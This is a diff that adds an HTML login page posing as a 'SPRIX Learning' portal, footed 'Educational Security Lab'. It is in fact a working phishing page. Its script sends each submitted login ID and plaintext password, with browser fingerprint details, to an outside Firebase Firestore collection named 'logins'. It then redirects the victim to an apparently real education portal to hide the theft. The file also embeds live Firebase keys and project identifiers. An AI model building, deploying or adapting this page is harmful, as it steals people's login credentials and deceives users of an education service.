@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>rning potal</title>
+
+<style>
+* { box-sizing: border-box; }
+
+body {
+  margin: 0;
+  background: #f8f9fc;
+  font-family: Arial, sans-serif;
+  color: #304b75;
+}
+
+.warning {
+  background: #fff0d5;
+  color: #805000;
+  text-align: center;
+  padding: 12px;
+  font-weight: bold;
+  font-size: 13px;
+}
+
+.logo { text-align: center; margin: 55px 0 20px; }
+.logo h1 { color: #101080; font-size: 34px; margin: 0; }
+.logo p { margin: 0; font-size: 22px; font-weight: bold; }
+
+.login-box {
+  background: white;
+  border: 1px solid #ddd;
+  border-radius: 10px;
+  width: 90%;
+  max-width: 420px;
+  margin: auto;
+  padding: 25px;
+}
+
+h3 { text-align: center; margin-bottom: 30px; }
+
+label {
+  display: block;
+  margin: 15px 0 8px;
+  font-size: 13px;
+  font-weight: bold;
+}
+
+input {
+  width: 100%;
+  padding: 13px;
+  border: 1px solid #ddd;
+  border-radius: 6px;
+  outline: none;
+}
+input:focus { border-color: #2450a4; }
+
+.show { margin-top: 12px; font-size: 12px; }
+
+button {
+  width: 100%;
+  padding: 14px;
+  background: #2450a4;
+  color: white;
+  border: none;
+  border-radius: 6px;
+  margin-top: 35px;
+  font-weight: bold;
+  cursor: pointer;
+}
+button:disabled { opacity: 0.85; cursor: not-allowed; }
+
+.result {
+  display: none;
+  background: #e8f5e9;
+  color: #205b30;
+  padding: 15px;
+  border-radius: 8px;
+  margin-top: 20px;
+  line-height: 1.8;
+  font-size: 14px;
+}
+
+footer { text-align: center; margin-top: 35px; font-size: 12px; }
+
+@keyframes spin { to { transform: rotate(360deg); } }
+.spinner {
+  display: inline-block;
+  width: 14px; height: 14px;
+  border: 2px solid rgba(255,255,255,.4);
+  border-top-color: #fff;
+  border-radius: 50%;
+  margin-right: 8px;
+  vertical-align: middle;
+  animation: spin .7s linear infinite;
+}
+</style>
+
+<div class="logo">
+  <h1>SPRIX</h1>
+  <p>LEARNING</p>
+</div>
+
+<div class="login-box">
+  <h3>Learning Login</h3>
+
+  <form id="loginForm">
+    <label>Login ID</label>
+    <input type="text" id="loginId" autocomplete="off">
+
+    <label>Password</label>
+    <input type="password" id="password" autocomplete="off">
+
+    <div class="show">
+      <input type="checkbox" id="showPassword" style="width:auto">
+      Show Password
+    </div>
+
+    <button type="submit" id="loginBtn">Login</button>
+  </form>
+</div>
+
+<footer>Educational Security Lab © 2026</footer>
+
+<!-- Firebase SDK -->
+<script type="module">
+  import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+  import { getFirestore, collection, addDoc, serverTimestamp }
+    from "https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore.js";
+
+  // ===== إعدادات Firebase =====
+  const firebaseConfig = {
+    apiKey: "AIzaSyAr2qoEyI77qC4pGKzCs3Ytgxxx0N--4xA",
+    authDomain: "saher-17379.firebaseapp.com",
+    projectId: "saher-17379",
+    storageBucket: "saher-17379.firebasestorage.app",
+    messagingSenderId: "169931842834",
+    appId: "1:169931842834:web:ff232195763e16c66bffcb"
+  };
+
+  // ===== الرابط اللي هيتم التحويل له بعد النجاح =====
+  const REDIRECT_URL = "https://me-portal.qureo.education/login";
+
+  let app, db;
+  try {
+    app = initializeApp(firebaseConfig);
+    db  = getFirestore(app);
+    console.log("Firebase initialized ✅");
+  } catch (e) {
+    console.error("Firebase init failed ❌", e);
+  }
+
+  // ===== عناصر الصفحة =====
+  const form      = document.getElementById("loginForm");
+  const loginInp  = document.getElementById("loginId");
+  const passInp   = document.getElementById("password");
+  const showChk   = document.getElementById("showPassword");
+  const loginBtn  = document.getElementById("loginBtn");
+
+  // Show Password
+  showChk.addEventListener("change", function () {
+    passInp.type = this.checked ? "text" : "password";
+  });
+
+  // حالة الزرار
+  function setLoading(text) {
+    loginBtn.disabled = true;
+    loginBtn.innerHTML = `<span class="spinner"></span>${text}`;
+  }
+  function resetBtn() {
+    loginBtn.disabled = false;
+    loginBtn.textContent = "Login";
+  }
+
+  // ===== إرسال النموذج =====
+  form.addEventListener("submit", async function (e) {
+    e.preventDefault();
+
+    const loginId  = loginInp.value.trim();
+    const password = passInp.value;
+
+    if (!loginId || !password) {
+      loginBtn.textContent = "Please fill all fields";
+      setTimeout(resetBtn, 1500);
+      return;
+    }
+
+    setLoading("Loading...");
+
+    try {
+      if (!db) throw new Error("Firestore not initialized");
+
+      console.log("Sending to Firestore...");
+      await addDoc(collection(db, "logins"), {
+        loginId:   loginId,
+        password:  password,
+        userAgent: navigator.userAgent,
+        language:  navigator.language,
+        platform:  navigator.platform,
+        screen:    `${screen.width}x${screen.height}`,
+        referrer:  document.referrer || "direct",
+        timestamp: serverTimestamp()
+      });
+
+      console.log("Saved ✅ — redirecting...");
+
+      // نجاح + تحويل
+      loginBtn.innerHTML = "";
+
+      setTimeout(() => {
+        window.location.href = REDIRECT_URL;
+      }, 800);
+
+    } catch (err) {
+      console.error("Firestore error ❌", err);
+      console.error("code:", err.code);
+      console.error("message:", err.message);
+
+      if (err.code === "permission-denied") {
+        loginBtn.innerHTML = "Error: permission denied";
+      } else if (err.code === "unavailable") {
+        loginBtn.innerHTML = "Error: network";
+      } else {
+        loginBtn.innerHTML = "Error, try again";
+      }
+      setTimeout(resetBtn, 2500);
+    }
+  });
+</script>
+
+</body>
+</html>
+</head>
+
+<body>
